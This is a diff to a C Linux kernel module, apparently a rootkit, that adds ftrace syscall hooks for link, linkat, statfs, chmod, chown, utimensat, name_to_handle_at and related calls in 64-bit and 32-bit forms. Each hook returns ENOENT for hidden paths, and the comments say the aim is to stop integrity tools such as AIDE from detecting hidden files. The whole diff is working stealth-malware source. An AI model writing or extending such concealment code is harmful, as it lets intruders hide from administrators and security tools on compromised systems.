@@ -517,6 +517,227 @@ static notrace void hook_acct_process(void)
 }
 #endif
 
+
+/* --- hidden-path oracles beyond the open/stat family ---------------------
+ * link(2)/linkat(2) can create a visible alias for a hidden inode without
+ * crossing any hooked path lookup; statfs/chmod/chown/utimensat succeed on
+ * hidden paths (a pure existence oracle, AIDE-style); name_to_handle_at +
+ * open_by_handle_at hands out a handle for the inode. All of these deny a
+ * hidden source/destination with ENOENT, matching the open/stat invariant.
+ */
+static notrace bool nch_path_blocked(const char __user *p)
+{
+    return p && (should_hide_path(p) || is_hidden_proc_path(p));
+}
+
+static asmlinkage long (*orig_link)(const struct pt_regs *);
+static asmlinkage long (*orig_linkat)(const struct pt_regs *);
+static asmlinkage long (*orig_statfs)(const struct pt_regs *);
+static asmlinkage long (*orig_chmod)(const struct pt_regs *);
+static asmlinkage long (*orig_fchmodat)(const struct pt_regs *);
+static asmlinkage long (*orig_chown)(const struct pt_regs *);
+static asmlinkage long (*orig_lchown)(const struct pt_regs *);
+static asmlinkage long (*orig_fchownat)(const struct pt_regs *);
+static asmlinkage long (*orig_utimensat)(const struct pt_regs *);
+static asmlinkage long (*orig_utimes)(const struct pt_regs *);
+static asmlinkage long (*orig_futimesat)(const struct pt_regs *);
+static asmlinkage long (*orig_name_to_handle_at)(const struct pt_regs *);
+
+static asmlinkage long (*orig_link32)(const struct pt_regs *);
+static asmlinkage long (*orig_linkat32)(const struct pt_regs *);
+static asmlinkage long (*orig_statfs32)(const struct pt_regs *);
+static asmlinkage long (*orig_chmod32)(const struct pt_regs *);
+static asmlinkage long (*orig_fchmodat32)(const struct pt_regs *);
+static asmlinkage long (*orig_chown32)(const struct pt_regs *);
+static asmlinkage long (*orig_lchown32)(const struct pt_regs *);
+static asmlinkage long (*orig_fchownat32)(const struct pt_regs *);
+static asmlinkage long (*orig_utimensat32)(const struct pt_regs *);
+static asmlinkage long (*orig_utimes32)(const struct pt_regs *);
+static asmlinkage long (*orig_futimesat32)(const struct pt_regs *);
+static asmlinkage long (*orig_name_to_handle_at32)(const struct pt_regs *);
+
+
+static notrace asmlinkage long hook_link32(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx) || nch_path_blocked((const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_link32(regs);
+}
+
+
+static notrace asmlinkage long hook_linkat32(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx) || should_hide_path_at((int)regs->dx, (const char __user *)regs->si))
+        return -ENOENT;
+    return orig_linkat32(regs);
+}
+
+
+static notrace asmlinkage long hook_statfs32(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_statfs32(regs);
+}
+
+
+static notrace asmlinkage long hook_chmod32(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_chmod32(regs);
+}
+
+
+static notrace asmlinkage long hook_chown32(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_chown32(regs);
+}
+
+
+static notrace asmlinkage long hook_lchown32(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_lchown32(regs);
+}
+
+
+static notrace asmlinkage long hook_utimes32(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->bx))
+        return -ENOENT;
+    return orig_utimes32(regs);
+}
+
+
+static notrace asmlinkage long hook_fchmodat32(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_fchmodat32(regs);
+}
+
+
+static notrace asmlinkage long hook_fchownat32(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_fchownat32(regs);
+}
+
+
+static notrace asmlinkage long hook_utimensat32(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_utimensat32(regs);
+}
+
+
+static notrace asmlinkage long hook_futimesat32(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_futimesat32(regs);
+}
+
+
+static notrace asmlinkage long hook_name_to_handle_at32(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->bx, (const char __user *)regs->cx))
+        return -ENOENT;
+    return orig_name_to_handle_at32(regs);
+}
+static notrace asmlinkage long hook_link(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->di) ||
+        nch_path_blocked((const char __user *)regs->si))
+        return -ENOENT;
+    return orig_link(regs);
+}
+
+static notrace asmlinkage long hook_linkat(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->di, (const char __user *)regs->si) ||
+        should_hide_path_at((int)regs->dx, (const char __user *)regs->r10) ||
+        nch_path_blocked((const char __user *)regs->r10))
+        return -ENOENT;
+    return orig_linkat(regs);
+}
+
+static notrace asmlinkage long hook_statfs(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->di))
+        return -ENOENT;
+    return orig_statfs(regs);
+}
+
+static notrace asmlinkage long hook_chmod(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->di))
+        return -ENOENT;
+    return orig_chmod(regs);
+}
+
+static notrace asmlinkage long hook_fchmodat(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->di, (const char __user *)regs->si))
+        return -ENOENT;
+    return orig_fchmodat(regs);
+}
+
+static notrace asmlinkage long hook_chown(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->di))
+        return -ENOENT;
+    return orig_chown(regs);
+}
+
+static notrace asmlinkage long hook_lchown(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->di))
+        return -ENOENT;
+    return orig_lchown(regs);
+}
+
+static notrace asmlinkage long hook_fchownat(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->di, (const char __user *)regs->si))
+        return -ENOENT;
+    return orig_fchownat(regs);
+}
+
+static notrace asmlinkage long hook_utimensat(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->di, (const char __user *)regs->si))
+        return -ENOENT;
+    return orig_utimensat(regs);
+}
+
+static notrace asmlinkage long hook_utimes(const struct pt_regs *regs)
+{
+    if (nch_path_blocked((const char __user *)regs->di))
+        return -ENOENT;
+    return orig_utimes(regs);
+}
+
+static notrace asmlinkage long hook_futimesat(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->di, (const char __user *)regs->si))
+        return -ENOENT;
+    return orig_futimesat(regs);
+}
+
+static notrace asmlinkage long hook_name_to_handle_at(const struct pt_regs *regs)
+{
+    if (should_hide_path_at((int)regs->di, (const char __user *)regs->si))
+        return -ENOENT;
+    return orig_name_to_handle_at(regs);
+}
+
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_creat",       hook_creat,       &orig_creat),
@@ -555,6 +776,31 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_execveat",    hook_execveat,     &orig_execveat),
     /* Process accounting: skip hidden PIDs. Optional — symbol absent when
      * CONFIG_BSD_PROCESS_ACCT=n; fh_install_hooks returns non-fatal error. */
+    HOOK("__x64_sys_link",       hook_link,       &orig_link),
+    HOOK("__x64_sys_linkat",     hook_linkat,     &orig_linkat),
+    HOOK("__x64_sys_statfs",     hook_statfs,     &orig_statfs),
+    HOOK("__x64_sys_chmod",      hook_chmod,      &orig_chmod),
+    HOOK("__x64_sys_fchmodat",   hook_fchmodat,   &orig_fchmodat),
+    HOOK("__x64_sys_chown",      hook_chown,      &orig_chown),
+    HOOK("__x64_sys_lchown",     hook_lchown,     &orig_lchown),
+    HOOK("__x64_sys_fchownat",   hook_fchownat,   &orig_fchownat),
+    HOOK("__x64_sys_utimensat",  hook_utimensat,  &orig_utimensat),
+    HOOK("__x64_sys_utimes",     hook_utimes,     &orig_utimes),
+    HOOK("__x64_sys_futimesat",  hook_futimesat,  &orig_futimesat),
+    HOOK("__x64_sys_name_to_handle_at", hook_name_to_handle_at,
+         &orig_name_to_handle_at),
+    HOOK("__ia32_sys_link", hook_link32, &orig_link32),
+    HOOK("__ia32_sys_linkat", hook_linkat32, &orig_linkat32),
+    HOOK("__ia32_sys_statfs", hook_statfs32, &orig_statfs32),
+    HOOK("__ia32_sys_chmod", hook_chmod32, &orig_chmod32),
+    HOOK("__ia32_sys_fchmodat", hook_fchmodat32, &orig_fchmodat32),
+    HOOK("__ia32_sys_chown", hook_chown32, &orig_chown32),
+    HOOK("__ia32_sys_lchown", hook_lchown32, &orig_lchown32),
+    HOOK("__ia32_sys_fchownat", hook_fchownat32, &orig_fchownat32),
+    HOOK("__ia32_sys_utimensat", hook_utimensat32, &orig_utimensat32),
+    HOOK("__ia32_sys_utimes", hook_utimes32, &orig_utimes32),
+    HOOK("__ia32_sys_futimesat", hook_futimesat32, &orig_futimesat32),
+    HOOK("__ia32_sys_name_to_handle_at", hook_name_to_handle_at32, &orig_name_to_handle_at32),
     HOOK("acct_process",          hook_acct_process, &orig_acct_process),
 };
 #else
